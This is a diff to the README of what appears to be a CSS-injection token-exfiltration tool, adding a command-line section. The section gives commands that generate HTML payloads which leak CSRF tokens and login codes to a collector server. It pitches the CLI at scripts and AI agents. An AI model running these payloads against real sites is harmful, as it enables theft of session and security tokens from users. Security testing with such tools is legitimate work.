@@ -170,6 +170,7 @@ A whole value that repeats a substring (e.g. `fffff`) leaks the same windows as 
 - Sample token with test HTML for verifying payloads in-browser
 - Automatic stitching once a burst of requests has finished
 - Blind mode: discovers fields from wordlists and extracts tokens of unknown length without selectors
+- Command line with JSON output for scripts and agents
 
 ## Getting started
 
@@ -198,6 +199,46 @@ Use the web UI to configure:
 | **charset** | hex (`0-9a-f`), alphanumeric (`A-Za-z0-9`), base64 (`A-Za-z0-9+/=`) or base64url (`A-Za-z0-9-_`). See [Charsets](#charsets) |
 | **window** | Hex: 4 chars (~99% accurate, ~4.03 MB) or 3 chars (~260 KB, longer tokens may give candidates). Other charsets: 3 chars plus case pairs (~3.2–4.2 MB) |
 | **host** | Hidden inputs only: which element fires the requests. `html:has()` (default) hosts on the root via `html:has(input…)`, which survives a missing or non-rendering next sibling, at the cost of one `:has()` test per rule. `next sibling (+)` uses `input+*` — smallest, but fails if the input has no rendering next sibling (e.g. it's the last child or another non-rendering element follows it). Anchors render themselves, so this is ignored for them. |
+
+### Command line
+
+Both modes are also available from the command line as `frag` (without the UI's sample tokens and test area), designed for scripts and AI agents: it never prompts, prints one JSON object on stdout (errors go to stderr) and writes payloads to a file rather than the terminal. Run it as `node bin/frag.js`, or `npm link` once to put `frag` on your `PATH`. `frag --help` documents every command and option.
+
+Start the collector in the background, then run each step as its own command:
+
+```bash
+frag serve &
+
+# Targeted: known selector, surrounding text and length
+frag payload --selector 'a[href*="token="]' --start 'token=' --end '&operation=login' --length 40 --out payload.html
+# ...inject payload.html...
+frag token --wait 60
+
+# Blind, one injection
+frag blind one-shot --out payload.html
+# ...inject payload.html...
+frag blind tokens --wait 60
+
+# Blind, two injections
+frag blind recon --out recon.html
+# ...inject recon.html...
+frag blind fields --wait 60
+frag blind extract --all --out payload.html     # or --field input:csrf --field a:code:alnum
+# ...inject payload.html...
+frag blind tokens --wait 60
+```
+
+- **Addresses**: commands use the collector at `http://127.0.0.1:3000`; change it with `--server` or `FRAG_SERVER` (and `frag serve --port`). If the browser rendering the payload reaches the collector at a different address, pass that as `--collector https://…` when writing the payload.
+- **Ambiguity**: every recovered token has an `ambiguous` flag. When it is true, `token` is only the first of the equally plausible `candidates`.
+- **State**: the collector holds one targeted and one blind configuration, shared with the web UI. Writing a payload replaces that mode's configuration and results.
+
+| Exit code | Meaning |
+|---|---|
+| 0 | Success (check `ambiguous`) |
+| 1 | Error, e.g. the collector isn't running |
+| 2 | Bad usage |
+| 3 | No result yet, or `--wait` ran out |
+| 4 | Requests arrived, but no token could be recovered from them |
 
 ### Testing
 
